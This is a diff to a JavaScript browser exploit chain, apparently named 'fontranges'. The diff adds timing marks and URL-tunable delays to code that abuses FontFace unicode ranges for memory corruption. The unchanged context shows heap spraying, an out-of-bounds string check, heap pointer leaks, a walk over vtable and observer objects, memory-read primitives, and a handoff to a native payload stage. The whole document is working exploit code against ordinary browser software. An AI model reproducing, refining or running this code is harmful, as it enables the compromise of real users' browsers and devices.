@@ -163,6 +163,8 @@ function fr_make_forge_spray(target_lo, target_hi, count, arr) {
 function fr_sync_cycle(d) {
   if (fr_stage + 1 > FR_MAX_CYCLES) throw new Error('FR_CYCLE_LIMIT');
   fr_stage++;
+  __perf_counters.frStageLast = fr_stage;
+  if (fr_stage > __perf_counters.frStageMax) __perf_counters.frStageMax = fr_stage;
   const s = fr_stage;
   fr_plan[s] = d;
   const ur = 'U+' + d.from.toString(16).toUpperCase() + '-' + d.to.toString(16).toUpperCase();
@@ -207,13 +209,41 @@ function fr_sync_write_pair(addrLo, addrHi, from, to, label) {
   fr_sync_cycle({ from, to, targetLo: addrLo, targetHi: addrHi, label });
 }
 
+// Yield delay after an async redirect. The earlier 10 ms default (v1.0.6) is
+// restored for every firmware: the faster 3 ms tuning caused intermittent
+// failures, so fast values are opt-in through the URL only.
+//   ?fryield=<ms>  (default 10)
+const FR_YIELD_MS = (function () {
+  try {
+    const m = /[?&]fryield=(\d+)/.exec(window.location.search || '');
+    if (!m) return 10;
+    const v = Number(m[1]);
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+  } catch (e) {
+    return 10;
+  }
+})();
+
+// Stage delay: 10 ms (v1.0.6-safe) is the default; lower it only via the URL.
+//   ?frdelay=<ms> / ?frstagedelay=<ms>  (default 10)
+const FR_STAGE_DELAY_MS = (function () {
+  try {
+    const m = /[?&]fr(?:stage)?delay=(\d+)/.exec(window.location.search || '');
+    if (!m) return 10;
+    const v = Number(m[1]);
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+  } catch (e) {
+    return 10;
+  }
+})();
+
 function fr_yield(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
-  await fr_yield(80);
+  await fr_yield(FR_YIELD_MS);
 }
 
 function fr_read_memory(address, length, label) {
@@ -312,6 +342,7 @@ async function fr_walk_step(idx) {
     if (vt_ok && otl !== 0 && fr_is_heap(otl, oth)) {
       fr_obs_client = fr_current_client;
       fr_obs_table = { lo: otl, hi: oth };
+      mark_time('fontranges: observer table found');
       fr_walk_mode = 'OBSERVER-IMPL';
       await fr_async_redirect(fr_ptr(otl, oth), 'OBSERVER-TABLE');
       return true;
@@ -381,6 +412,7 @@ async function fr_walk_step(idx) {
       return false;
     }
     fr_observer = { lo: ol, hi: oh };
+    mark_time('fontranges: observer found');
     fr_walk_mode = 'WRAPPER';
     await fr_async_redirect(fr_ptr(ol, oh), 'OBSERVER');
     return true;
@@ -398,6 +430,7 @@ async function fr_walk_step(idx) {
       return false;
     }
     fr_wrapper = { lo: wl, hi: wh };
+    mark_time('fontranges: wrapper found');
     fr_walk_mode = 'FUNCTION';
     await fr_async_redirect(fr_ptr(wl, wh), 'ORIG-WRAPPER');
     return true;
@@ -435,6 +468,7 @@ async function fr_walk_step(idx) {
     }
     fr_M = fr_B + FR_ZERO_SCAN_OFF + run * 8;
     fr_log('ZERO-RUN', 'off=0x' + (run * 8).toString(16) + ';M=0x' + hex64(fr_M));
+    mark_time('fontranges: zero run found');
     fr_walk_mode = 'DONE';
     return true;
   }
@@ -447,6 +481,7 @@ async function fr_walk_step(idx) {
 
 async function fr_init_walk() {
   try {
+    mark_time('fontranges: client walk start');
     for (let i = 0; i < 3; i++) fr_sync_cycle(fr_plan[3 + i]);
     await fr_async_redirect(fr_ptr(fr_leaked_lo, fr_leaked_hi), 'FA');
 
@@ -485,6 +520,7 @@ async function fr_init_walk() {
       if (fr_is_heap(clo, chi)) fr_bucket_list.push({ lo: clo, hi: chi });
     }
     fr_log('BUCKET-COUNT', fr_bucket_list.length);
+    mark_time('fontranges: buckets collected');
     if (!fr_bucket_list.length) {
       fr_abort('no-client-bucket');
       return;
@@ -528,12 +564,14 @@ function fr_find_wrapper() {
 
 function fr_finish_init() {
   try {
+    mark_time('fontranges: client walk done');
     fr_log('HANDOFF_BEGIN', 'cf=0x' + hex64(fr_cf));
     const found = fr_find_wrapper();
     if (!found) {
       fr_abort('HANDOFF_WRAPPER_MISS');
       return;
     }
+    mark_time('fontranges: wrapper impl validated');
     target = fr_face5;
     if (!target) {
       fr_abort('HANDOFF_TARGET_MISS');
@@ -564,6 +602,7 @@ function fr_finish_init() {
 
     configure_map_face = fr_configure_map_face;
     fr_log('HANDOFF_READY', 'wrapper=0x' + hex64(found.weak_face) + '|backing=0x' + hex64(found.backing) + '|cf=0x' + hex64(fr_cf));
+    mark_time('fontranges: handoff -> native');
     boot_native_stage(fr_handoff).catch((error) => verdict('STAGE_BOOT|' + String((error && error.message) || error).slice(0, 120), 'fail'));
   } catch (e) {
     fr_abort('HANDOFF_' + String((e && e.message) || e).slice(0, 120));
@@ -571,6 +610,7 @@ function fr_finish_init() {
 }
 
 function fr_init_stage_two() {
+  mark_time('fontranges: stage 2');
   fr_stage = 2;
   const face2 = new FontFace('FR2', 'local(serif)', { unicodeRange: 'U+2-10FFFF' });
   face2.loaded;
@@ -583,6 +623,7 @@ function fr_init_stage_two() {
     fr_log('S2-X', e.name);
   }
   setTimeout(function () {
+    /* Delay was a fixed 100 ms; tune from URL: ?frdelay=<ms> (default 20). */
     fr_corrupted = fr_spray[0][fr_hit_string];
     if (fr_corrupted.length <= 824) {
       fr_abort('no-OOB');
@@ -601,10 +642,11 @@ function fr_init_stage_two() {
       fr_plan[3 + i] = { from: ds[i].from, to: ds[i].to, targetLo: a.lo, targetHi: a.hi, label: 'FA-VT-P' + i };
     }
     fr_init_walk();
-  }, 100);
+  }, FR_STAGE_DELAY_MS);
 }
 
 function fr_init_stage_one() {
+  mark_time('fontranges: stage 1');
   const face1 = new FontFace('FR1', 'local(serif)');
   fr_stage = 1;
   face1.loaded;
@@ -644,8 +686,9 @@ function fr_init_stage_one() {
       return;
     }
     fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
+    mark_time('fontranges: stage1 leak found');
     fr_init_stage_two();
-  }, 100);
+  }, FR_STAGE_DELAY_MS);
 }
 
 function fr_prepare() {
@@ -693,9 +736,11 @@ function fr_prepare() {
 
 async function fontranges_main() {
   if (!check_environment()) return userland_done;
+  mark_time('fontranges: start');
   logger.info('fontRanges native entry: read-only bootstrap');
   try { new Worker('/hb.js'); } catch (ignore_hb) {}
   fr_prepare();
+  mark_time('fontranges: prepared (256 canvases)');
   read_memory = fr_read_memory;
   fail_after(120000);
   fr_init_stage_one();
